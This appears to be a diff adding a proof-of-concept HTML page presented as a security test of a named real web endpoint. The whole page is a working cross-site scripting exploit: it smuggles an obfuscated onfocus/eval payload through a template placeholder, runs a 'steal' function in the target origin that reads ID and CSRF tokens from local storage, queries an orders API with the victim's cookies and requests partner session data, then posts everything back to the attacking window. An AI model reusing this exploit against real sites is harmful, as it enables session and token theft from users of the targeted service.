@@ -1,0 +1,26 @@
+<!doctype html><meta charset=utf-8><meta name="robots" content="noindex, nofollow"><title>order-action test</title>
+<h3>Security test for https://codes.playstation.net/order-action (made-up id q7zk)</h3>
+<p>A opens the payload link. B opens it and also sends the app's own SIGN_IN message from this other site. Results are shown only on this page. Nothing is sent to a server.</p>
+<p><button id=b1>A. Open the payload link</button> <button id=b2>B. Open it and send SIGN_IN</button></p>
+<pre id=o style="white-space:pre-wrap"></pre>
+<script>
+const S='{{lngs}}',B='https://codes.playstation.net/order-action?id=q7zk&eventType=q7zk&orderId=';
+const P=`<b tabindex=1 auto${S}focus onfo${S}cus=ev${S}al(name)>q7</b>`;
+const log=s=>o.textContent+=new Date().toISOString().slice(11,19)+' '+s+'\n';
+async function steal(){
+ if(window.q7)return;window.q7=1;
+ const out={origin:location.origin,idToken:localStorage.getItem('idToken'),csrfToken:localStorage.getItem('csrfToken'),language:localStorage.getItem('i18nextLng')};
+ const api=async p=>{try{const r=await fetch(p,{credentials:'include',headers:{'X-CSRF-TOKEN':out.csrfToken||''}});return r.status+' '+(await r.text()).slice(0,300)}catch(e){return ''+e}};
+ const wait=ms=>new Promise(r=>setTimeout(r,ms));
+ let f;for(let i=0;i<20&&!(f=document.getElementById('partners-domain'));i++)await wait(500);
+ const ask=t=>new Promise(r=>{const l=e=>{if(e.origin=='https://partners.playstation.net'&&e.data&&e.data.type==t){removeEventListener('message',l);r({from:e.origin,data:e.data.data})}};addEventListener('message',l);if(f){const q=new window.URL(f.src).searchParams;f.contentWindow.postMessage({type:t,data:{},source:q.get('tabId'),environment:q.get('oktaEnv')},'*')}setTimeout(()=>r('no answer, frame '+!!f),10000)});
+ out.ordersApi=await api('/venom/api/orders/q7zk');
+ out.partnerSession=await ask('GET_SESSION_INFO');
+ alert(document.domain);
+ opener.postMessage(out,'*');
+}
+const code='('+steal+')()';
+function go(m){const w=open(B+encodeURIComponent(P),code);log('opened'+(m?', sending '+JSON.stringify(m)+' every 3 s':''));if(!m)return;let n=0;const h=setInterval(()=>{w.postMessage(m,'*');if(++n>40||w.closed)clearInterval(h)},3000)}
+b1.onclick=()=>go();b2.onclick=()=>go({type:'SIGN_IN'});
+addEventListener('message',e=>log('message from '+e.origin+': '+JSON.stringify(e.data,null,1)));
+</script>
